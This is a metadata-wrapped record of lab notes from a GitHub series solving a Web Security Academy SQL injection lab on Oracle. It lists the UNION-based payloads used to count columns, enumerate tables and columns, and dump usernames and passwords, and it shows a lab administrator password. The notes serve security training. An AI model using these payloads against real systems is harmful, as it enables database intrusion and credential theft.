@@ -1,0 +1,18 @@
+id: wsa/sql-injection/lab-10/notes.txt
+title: Notes
+category: Payloads
+tool: null
+vuln_class: Sql Injection
+tags:
+- wsa
+- sql-injection
+source_repo: Web-Security-Academy-Series
+source_path: sql-injection/lab-10/notes.txt
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/sql-injection/lab-10/notes.txt
+source_license: GPL-3.0-or-later
+upstream_hash: a114e2e28aaa6d6421796943e03a240a57e3905a2e422c8e5812403a1bc8c853
+ingest_hash: d74f48e96e7b58a7e4dab5c916a95e2740eaaeb63eb988cfe8678af6cf33e03c
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: "Lab #10 - SQL injection attack, listing the database contents on Oracle\n\nEnd Goals:\n- Determine which table contains the usernames and passwords\n- Determine the column names in table\n- Output the content of the table\n- Login as the administrator user \n\nAnalysis:\n\n1) Determine the number of columns\n' order by 3-- -> internal server error\n\n3 - 1 = 2\n\n2) Find data type of columns\n' UNION select 'a', 'a' from DUAL--\n-> Oracle database\n-> both columns accept type text\n\n3) Output the list of tables in the database\n\n' UNION SELECT table_name, NULL FROM all_tables--\n\nUSERS_JYPOMG\n\n4) Output the column names of the users table\n\n' UNION SELECT column_name, NULL FROM all_tab_columns WHERE table_name = 'USERS_JYPOMG'-- \n\nUSERNAME_LDANZP\nPASSWORD_DYZWEQ\n\n5) Output the list of usernames/passwords\n\n' UNION select USERNAME_LDANZP, PASSWORD_DYZWEQ from USERS_JYPOMG--\n\nadministrator\nc30j8bn7ejg50isvbiie"
